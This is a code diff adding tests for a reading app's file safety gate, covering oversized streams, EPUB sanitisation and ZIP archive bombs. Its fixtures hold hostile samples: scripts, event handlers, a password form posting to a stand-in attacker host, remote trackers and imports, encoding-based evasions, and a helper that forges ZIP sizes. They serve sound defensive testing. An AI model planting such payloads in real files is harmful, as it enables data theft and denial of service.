@@ -1,5 +1,6 @@
 // Test point 1: the server API. Every file from a Source passes the file
 // safety gate before the server hands it to the app.
+import { strFromU8, strToU8, unzipSync, zipSync, type Zippable } from "fflate";
 import { afterEach, describe, expect, it } from "vitest";
 import type { ReleaseContent } from "@global-reader/domain";
 import { createStandInConnector, type StandInCatalogue } from "../src/connectors/stand-in";
@@ -141,5 +142,219 @@ describe("disguised files", () => {
   it("refuses text that is not valid UTF-8", async () => {
     const latin1 = new Uint8Array([0x63, 0x61, 0x66, 0xe9, 0x20, 0x6e, 0x6f, 0x69, 0x72]); // "café noir" in Latin-1
     expect(await refusal(await fetchText("text", latin1))).toMatch(/not one of the accepted kinds/);
+  });
+});
+
+describe("oversized files", () => {
+  const limits = { maxFileBytes: 1024 };
+
+  it("accepts a file within the size limit", async () => {
+    const res = await fetchText("text", "a".repeat(1024), { fileLimits: limits });
+    expect(res.status).toBe(200);
+  });
+
+  it("refuses a file over the size limit", async () => {
+    const res = await fetchText("text", "a".repeat(1025), { fileLimits: limits });
+    expect(await refusal(res)).toMatch(/larger than the 1 KB limit/);
+  });
+
+  it("stops downloading a file that streams past the size limit", async () => {
+    let sent = 0;
+    const endless = new ReadableStream<Uint8Array>({
+      pull(controller) {
+        sent += 256;
+        controller.enqueue(new Uint8Array(256).fill(0x61));
+      },
+    });
+    const connector = createStandInConnector({
+      catalogue: {
+        source: { id: SOURCE, name: "Shelf" },
+        mediaTypes: ["Book"],
+        listings: [],
+        releases: [],
+        contents: { "release-1": { kind: "text", format: "text", url: "shelf:endless" } },
+      },
+    });
+    connector.fetchFile = async () => new Response(endless);
+    server = await startTestServer({ connectors: [connector], fileLimits: limits });
+    const token = await server.logIn();
+
+    const res = await server.fetch(`/api/sources/${SOURCE}/releases/release-1/files/0`, { token });
+
+    expect(await refusal(res)).toMatch(/larger than the 1 KB limit/);
+    expect(sent).toBeLessThan(64 * 1024);
+  });
+});
+
+/** Builds an EPUB the way the EPUB (OCF) specification lays one out. */
+function epub(files: Record<string, string | Uint8Array>): Uint8Array {
+  const entries: Zippable = { mimetype: [strToU8("application/epub+zip"), { level: 0 }] };
+  const all: Record<string, string | Uint8Array> = {
+    "META-INF/container.xml":
+      `<?xml version="1.0"?><container version="1.0" xmlns="urn:oasis:names:tc:opendocument:xmlns:container">` +
+      `<rootfiles><rootfile full-path="OEBPS/content.opf" media-type="application/oebps-package+xml"/></rootfiles></container>`,
+    ...files,
+  };
+  for (const [name, data] of Object.entries(all)) entries[name] = typeof data === "string" ? strToU8(data) : data;
+  return zipSync(entries);
+}
+
+function xhtml(body: string, head = ""): string {
+  return (
+    `<?xml version="1.0" encoding="utf-8"?>\n<!DOCTYPE html>\n` +
+    `<html xmlns="http://www.w3.org/1999/xhtml" xmlns:epub="http://www.idpf.org/2007/ops">` +
+    `<head><title>Chapter</title>${head}</head><body>${body}</body></html>`
+  );
+}
+
+async function epubFiles(res: Response): Promise<Record<string, string>> {
+  expect(res.status).toBe(200);
+  expect(res.headers.get("content-type")).toBe("application/epub+zip");
+  const files = unzipSync(new Uint8Array(await res.arrayBuffer()));
+  return Object.fromEntries(Object.entries(files).map(([name, data]) => [name, strFromU8(data)]));
+}
+
+describe("EPUBs", () => {
+  it("passes a harmless EPUB through with its text and pictures intact", async () => {
+    const chapter = xhtml(
+      `<h1>Chapter 1</h1><p>It is a truth <em>universally</em> acknowledged.</p>` +
+        `<img src="../images/plate.png" alt="Plate 1"/><a href="chapter-2.xhtml">Next</a>`,
+      `<link rel="stylesheet" href="../style.css"/>`,
+    );
+    const res = await fetchText("epub", epub({ "OEBPS/text/chapter-1.xhtml": chapter, "OEBPS/images/plate.png": SIGNATURES.png }));
+    const files = await epubFiles(res);
+    expect(Object.keys(files)[0]).toBe("mimetype");
+    expect(files.mimetype).toBe("application/epub+zip");
+    const kept = files["OEBPS/text/chapter-1.xhtml"]!;
+    expect(kept).toContain("<h1>Chapter 1</h1>");
+    expect(kept).toContain("<p>It is a truth <em>universally</em> acknowledged.</p>");
+    expect(kept).toContain(`src="../images/plate.png"`);
+    expect(kept).toContain(`href="chapter-2.xhtml"`);
+    expect(kept).toContain(`href="../style.css"`);
+    expect(files["OEBPS/images/plate.png"]).toBe(strFromU8(SIGNATURES.png));
+  });
+
+  it("strips scripts, event handlers, forms, embedded objects and remote resources", async () => {
+    const chapter = xhtml(
+      `<p onclick="steal()" class="lead">Keep this text.</p>` +
+        `<script>steal()</script><script src="https://evil.example/x.js"></script>` +
+        `<form action="https://evil.example/collect"><p>Form text.</p><input name="password"/><button>Send</button></form>` +
+        `<iframe src="https://evil.example/frame"></iframe><object data="movie.swf"></object><embed src="x.swf"/>` +
+        `<img src="https://evil.example/tracker.gif" alt="tracker"/><img src="../images/plate.png" onerror="steal()" alt="plate"/>` +
+        `<a href="javascript:steal()">bad link</a>` +
+        `<svg xmlns="http://www.w3.org/2000/svg"><script>steal()</script><image href="https://evil.example/i.png"/></svg>` +
+        `<div style="background: url(https://evil.example/bg.png)">Styled text.</div>`,
+      `<script>steal()</script><link rel="stylesheet" href="https://evil.example/s.css"/>` +
+        `<style>@import url("https://evil.example/i.css"); body { background: url('https://evil.example/b.png') }</style>` +
+        `<meta http-equiv="refresh" content="0; url=https://evil.example/"/><base href="https://evil.example/"/>`,
+    );
+    const res = await fetchText(
+      "epub",
+      epub({
+        "OEBPS/text/chapter-1.xhtml": chapter,
+        "OEBPS/scripts/app.js": "steal()",
+        "OEBPS/images/map.svg": `<svg xmlns="http://www.w3.org/2000/svg" onload="steal()"><script>steal()</script><rect width="1" height="1"/></svg>`,
+        "OEBPS/style.css": `@import "https://evil.example/i.css"; p { background-image: url(https://evil.example/p.png); color: black }`,
+      }),
+    );
+    const files = await epubFiles(res);
+
+    const everything = Object.values(files).join("\n");
+    expect(everything).not.toMatch(/steal\(\)/);
+    expect(everything).not.toContain("evil.example");
+    expect(everything).not.toMatch(/<(script|form|input|button|iframe|object|embed|meta|base)\b/i);
+    expect(everything).not.toMatch(/\son\w+=/i);
+    expect(files).not.toHaveProperty("OEBPS/scripts/app.js");
+
+    const kept = files["OEBPS/text/chapter-1.xhtml"]!;
+    expect(kept).toContain(`<p class="lead">Keep this text.</p>`);
+    expect(kept).toContain("Form text.");
+    expect(kept).toContain("Styled text.");
+    expect(kept).toContain(`src="../images/plate.png"`);
+    expect(files["OEBPS/images/map.svg"]).toContain("<rect");
+    expect(files["OEBPS/style.css"]).toContain("color: black");
+  });
+
+  it("strips active content hidden behind character references and CSS escapes", async () => {
+    const chapter = xhtml(
+      `<p>Caf&#233; &amp; tea&#160;time.</p>` +
+        `<a href="&#106;avascript:steal()">link</a><img src="&#104;ttps://evil.example/a.png" alt="a"/>` +
+        `<div style="background: url(&#104;ttps://evil.example/b.png)">b</div>` +
+        `<div style="background: url(\\68ttps://evil.example/c.png)">c</div>`,
+    );
+    const files = await epubFiles(await fetchText("epub", epub({ "OEBPS/text/chapter-1.xhtml": chapter })));
+    const kept = files["OEBPS/text/chapter-1.xhtml"]!;
+    expect(kept).not.toContain("evil.example");
+    expect(kept).not.toMatch(/avascript/);
+    expect(kept).toContain("<p>Caf&#233; &amp; tea&#160;time.</p>");
+  });
+
+  it("refuses a ZIP archive that is not an EPUB", async () => {
+    const zip = zipSync({ "readme.txt": strToU8("hello") });
+    expect(await refusal(await fetchText("epub", zip))).toMatch(/not one of the accepted kinds/);
+  });
+
+  it("refuses a damaged EPUB", async () => {
+    const whole = epub({ "OEBPS/text/chapter-1.xhtml": xhtml("<p>Text</p>") });
+    expect(await refusal(await fetchText("epub", whole.subarray(0, whole.byteLength - 30)))).toMatch(/damaged/i);
+  });
+});
+
+describe("archive bombs", () => {
+  const limits = { maxArchiveEntries: 20, maxUnpackedBytes: 1024 * 1024 };
+
+  it("refuses an EPUB with too many files", async () => {
+    const files: Record<string, string> = {};
+    for (let i = 0; i < 25; i++) files[`OEBPS/text/${i}.xhtml`] = xhtml(`<p>${i}</p>`);
+    expect(await refusal(await fetchText("epub", epub(files), { fileLimits: limits }))).toMatch(/more than 20 files/);
+  });
+
+  it("refuses an EPUB that unpacks to more than the limit", async () => {
+    const zeros = new Uint8Array(2 * 1024 * 1024);
+    const res = await fetchText("epub", epub({ "OEBPS/zeros.bin": zeros }), { fileLimits: limits });
+    expect(await refusal(res)).toMatch(/unpacks to more than 1 MB/);
+  });
+
+  it("refuses an EPUB that lies about how large its files unpack", async () => {
+    const zeros = new Uint8Array(2 * 1024 * 1024);
+    const bomb = claimSize(epub({ "OEBPS/zeros.bin": zeros }), "OEBPS/zeros.bin", 100);
+    const res = await fetchText("epub", bomb, { fileLimits: limits });
+    expect(await refusal(res)).toMatch(/unpacks to more than 1 MB|damaged/);
+  });
+});
+
+/** Rewrites the uncompressed size a ZIP records for one entry, in both of its headers. */
+function claimSize(zip: Uint8Array, name: string, size: number): Uint8Array {
+  const out = zip.slice();
+  const view = new DataView(out.buffer);
+  const encoded = strToU8(name);
+  for (let i = 0; i + 4 <= out.byteLength; i++) {
+    const signature = view.getUint32(i, true);
+    const [sizeAt, nameAt] =
+      signature === 0x04034b50 ? [22, 30] : signature === 0x02014b50 ? [24, 46] : [undefined, undefined];
+    if (sizeAt === undefined) continue;
+    const nameLength = view.getUint16(i + nameAt - 4 - (signature === 0x02014b50 ? 14 : 0), true);
+    if (nameLength !== encoded.length) continue;
+    if (!encoded.every((b, j) => out[i + nameAt + j] === b)) continue;
+    view.setUint32(i + sizeAt, size, true);
+  }
+  return out;
+}
+
+describe("the built-in stand-in Source", () => {
+  it.each([
+    ["magus-1-en", "image/png"],
+    ["pride-1-en", "text/plain; charset=utf-8"],
+  ])("serves Release %s through the gate", async (releaseId, mimeType) => {
+    server = await startTestServer();
+    const token = await server.logIn();
+    const res = await server.fetch(`/api/sources/stand-in/releases/${releaseId}/content`, { token });
+    const content = (await res.json()) as ReleaseContent;
+    const urls = content.kind === "image" ? content.pages.map((p) => p.url) : [content.url];
+    for (const url of urls) {
+      const file = await server.fetch(url, { token });
+      expect(file.status).toBe(200);
+      expect(file.headers.get("content-type")).toBe(mimeType);
+    }
   });
 });
